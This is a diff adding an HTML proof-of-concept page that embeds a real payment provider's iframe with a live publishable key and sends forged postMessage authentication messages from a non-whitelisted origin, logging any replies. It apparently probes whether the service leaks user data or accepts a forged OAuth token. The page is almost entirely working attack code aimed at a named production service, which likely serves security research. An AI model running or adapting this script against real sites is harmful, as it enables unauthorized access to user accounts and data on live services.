@@ -1,0 +1,30 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>Forged postMessage test vs x-iframe.moonpay.com with publishableKey</title></head>
+<body>
+<h1>Attacker-origin forged postMessage test (x-iframe with publishableKey)</h1>
+<p>Frames x-iframe.moonpay.com with the publishable key used by x-trade.moonpay.com and sends forged protocol messages from a non-whitelisted origin, logging every reply.</p>
+<pre id="log" style="white-space:pre-wrap"></pre>
+<iframe id="xi" src="https://x-iframe.moonpay.com/?publishableKey=moon_pk_live_0ae6cc8e21d1a993d04179b82088cf1f" width="480" height="320"></iframe>
+<script>
+var logEl = document.getElementById('log');
+function log(){ var s = Array.prototype.join.call(arguments,' '); logEl.textContent += s + '\n'; }
+window.addEventListener('message', function(e){
+  var d; try { d = JSON.stringify(e.data); } catch(err) { d = String(e.data); }
+  log('MSG from', e.origin, (d||'').slice(0,800));
+});
+var pk = 'moon_pk_live_0ae6cc8e21d1a993d04179b82088cf1f';
+var xi = document.getElementById('xi');
+var xiLoaded = false;
+xi.addEventListener('load', function(){ xiLoaded = true; log('x-iframe load event'); });
+setTimeout(function(){
+  if (xiLoaded) {
+    try {
+      xi.contentWindow.postMessage({id:'11111111-1111-4111-8111-111111111111', type:'auth', method:'VERIFY_OAUTH', payload:{publishableKey:pk, token:'forged-token-from-attacker'}}, '*');
+      xi.contentWindow.postMessage({id:'44444444-4444-4444-8444-444444444444', type:'auth', method:'GET_USER', payload:{publishableKey:pk}}, '*');
+      xi.contentWindow.postMessage({id:'55555555-5555-4555-8555-555555555555', type:'auth', method:'CLOSE', payload:{publishableKey:pk}}, '*');
+    } catch(err) { log('xi post err', err); }
+  } else { log('xi not loaded at 6s'); }
+}, 6000);
+</script>
+</body></html>
